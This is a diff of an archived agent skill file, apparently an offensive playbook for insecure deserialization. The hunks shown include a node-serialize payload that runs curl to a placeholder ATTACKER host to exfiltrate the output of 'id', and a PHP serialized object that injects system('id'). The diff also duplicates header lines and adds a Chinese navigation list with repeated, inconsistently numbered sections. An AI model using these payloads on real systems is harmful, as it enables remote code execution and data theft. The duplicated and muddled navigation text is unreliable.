@@ -1,10 +1,15 @@
 <!-- archived from /root/.hermes/skills/security/deserialization-insecure/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/deserialization-insecure/SKILL.md on 2026-10-21 -->
+
 ---
 name: deserialization-insecure
 description: >-
   Insecure deserialization playbook. Use when Java, PHP, or Python applications deserialize untrusted data via ObjectInputStream, unserialize, pickle, or similar mechanisms that may lead to RCE, file access, or privilege escalation.
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/deserialization-insecure`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/deserialization-insecure/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/deserialization-insecure`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/deserialization-insecure/…')`，不要相对 `references/legacy/` 解析。
 
@@ -565,7 +570,7 @@ var payload = '{"rce":"_$$ND_FUNC$$_function(){require(\'child_process\').exec(\
 // When unserialize() processes this, it executes the function
 
 // Full HTTP exploit (in cookie or body):
-{"username":"_$$ND_FUNC$$_function(){require('child_process').exec('curl http://ATTACKER/?x=$(id|base64)',function(e,o,s){});}()","email":"<EMAIL-REDACTED>"}
+{"username":"_$$ND_FUNC$$_function(){require('child_process').exec('curl http://ATTACKER/?x=$(id|base64)',function(e,o,s){});}()","email":"test@test.com"}
 ```
 
 ### funcster
@@ -727,3 +732,18 @@ $b = ";}system('id');/*";
 // In serialized form (with private property \0ClassName\0):
 O:8:"ClassName":2:{s:13:"\0ClassName\0func";s:15:"create_function";s:12:"\0ClassName\0arg";s:18:";}system('id');/*";}
 ```
+
+## 壳层新增（2026-11-21 同步）
+
+## 全文导航（已拆分）
+主卡保留前 8 节；其余 9 节在 `references/full.md`：
+- 8. RUBY DESERIALIZATION
+- 9. .NET DESERIALIZATION
+- 10. NODE.JS DESERIALIZATION
+- RUBY DESERIALIZATION
+- .NET DESERIALIZATION
+- NODE.JS DESERIALIZATION
+- 11. RUBY DESERIALIZATION
+- 12. .NET DESERIALIZATION
+- 13. NODE.JS DESERIALIZATION
+加载：`skill_view(name='deserialization-insecure', file_path='references/full.md')`
